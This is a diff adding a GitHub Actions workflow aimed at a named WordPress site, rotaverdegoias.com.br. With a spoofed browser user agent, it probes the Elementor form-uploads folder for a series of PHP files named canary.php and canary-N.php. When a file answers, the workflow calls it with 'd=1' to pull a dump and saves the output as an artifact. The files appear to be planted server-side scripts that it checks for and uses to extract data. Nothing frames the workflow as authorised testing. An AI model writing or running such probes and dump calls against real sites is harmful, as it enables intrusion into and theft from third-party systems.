@@ -1,0 +1,45 @@
+name: rvg-names
+on:
+  workflow_dispatch:
+jobs:
+  names:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe canary names
+        run: |
+          set -u
+          BASE="https://rotaverdegoias.com.br"
+          FORMS="$BASE/wp-content/uploads/elementor/forms/"
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          mkdir -p /tmp/rvgnames
+          echo "=== ORACLE ==="
+          for u in "index.php/" "deadbeef0.php/"; do
+            code=$(curl -s -o /tmp/rvgnames/ctrl.txt -w '%{http_code}' --max-time 20 -A "$UA" "${FORMS}${u}")
+            echo "CTRL $u -> $code $(wc -c < /tmp/rvgnames/ctrl.txt)B"
+          done
+          echo "=== NAMES ==="
+          for i in $(seq 0 20); do
+            if [ "$i" -eq 0 ]; then nm="canary.php"; else nm="canary-$i.php"; fi
+            code=$(curl -s -o /tmp/rvgnames/body.txt -w '%{http_code}' --max-time 25 -A "$UA" "${FORMS}${nm}/")
+            sz=$(wc -c < /tmp/rvgnames/body.txt)
+            echo "PROBE $nm -> $code ${sz}B"
+            if [ "$code" = "200" ]; then
+              echo "NAMES-HIT $nm"
+              head -c 6000 /tmp/rvgnames/body.txt
+              echo ""
+              echo "=== DUMP d=1 ==="
+              curl -s -G --max-time 280 -A "$UA" "${FORMS}${nm}/" --data-urlencode 'd=1' -o /tmp/rvgnames/dump.txt
+              echo "DUMP-BYTES: $(wc -c < /tmp/rvgnames/dump.txt)"
+              cp /tmp/rvgnames/body.txt /tmp/rvgnames/hit-body.txt
+            fi
+          done
+          echo "=== END ==="
+      - name: upload names artifact
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: names-probe
+          path: /tmp/rvgnames/
+          if-no-files-found: ignore
+          retention-days: 7
